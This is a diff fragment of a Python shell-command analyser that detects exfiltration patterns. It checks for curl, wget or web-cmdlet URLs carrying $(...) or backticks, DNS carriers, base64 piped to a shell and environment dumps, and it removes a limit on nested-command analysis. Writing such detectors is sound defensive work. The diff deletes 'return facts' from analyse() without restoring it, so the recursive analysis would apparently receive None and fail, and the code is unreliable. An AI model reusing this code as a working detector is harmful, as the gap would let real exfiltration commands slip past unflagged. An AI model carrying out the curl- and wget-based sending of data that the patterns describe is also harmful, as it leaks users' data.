         facts.send_hosts.extend(h for h in remote_hosts if h not in facts.send_hosts)
-    if not facts.sends and _URL_CARRIER.search(command):
+    if not facts.sends and _url_carries(command):
         facts.sends.append("data put into the address of a request")
         facts.send_hosts.extend(h for h in remote_hosts if h not in facts.send_hosts)
     m = _DNS_CARRIER.search(command)
@@ -680,15 +938,39 @@ def analyse(command: str, shell: str = "", remotes: dict[str, str] | None = None
         if not windows:
             nested.extend((inner, shell) for inner in _BACKTICKS.findall(command))
             nested.extend((_decode(b64, "utf-8"), "bash") for b64 in _BASE64_TO_SHELL.findall(command))
-        for text, inner_shell in [(t, s) for t, s in nested if t.strip() and t != command][:_MAX_NESTED]:
+        # Every one is read: a limit on their number would let harmless ones hide the next. Each text is read once.
+        for text, inner_shell in dict.fromkeys((t, s) for t, s in nested if t.strip() and t != command):
             _merge(facts, analyse(text, inner_shell, {**known_remotes, **facts.remotes}, _depth + 1))
-    return facts
+
+
+def _url_carries(command: str) -> bool:
+    """A URL after curl, wget or a web cmdlet, in the same simple command, with $(...) or a backtick right after it.
+
+    Each run of URL characters is looked at once: "http://http://..." is one run, not one try for each "http".
+    """
+    done = -1
+    for m in _FETCHER.finditer(command):
+        if m.start() < done:
+            continue
+        stop = _STOPS.search(command, m.end())
+        end = stop.start() if stop else len(command)
+        done = end + 1
+        for url in _URL_RUN.finditer(command, m.end(), end):
+            after = command[url.end():url.end() + 3]
+            if after.startswith(("$(", "`")) or (after[:1] in "'\"" and after[1:].startswith(("$(", "`"))):
+                return True
+    return False
 
 
 def _merge(facts: CommandFacts, inner: CommandFacts) -> None:
     facts.pipe_to_shell = facts.pipe_to_shell or inner.pipe_to_shell
     facts.dumps_env = facts.dumps_env or inner.dumps_env
     facts.remotes.update(inner.remotes)
+    facts.texts.extend(inner.texts)
     for name in ("programs", "hosts", "sends", "send_hosts", "destructive", "tokens", "written"):
         mine = getattr(facts, name)
-        mine.extend(x for x in getattr(inner, name) if x not in mine)
+        have = set(mine)                    # a set: a command of 40,000 words is merged in one pass, not in 40,000
+        for x in getattr(inner, name):
+            if x not in have:
+                have.add(x)
+                mine.append(x)
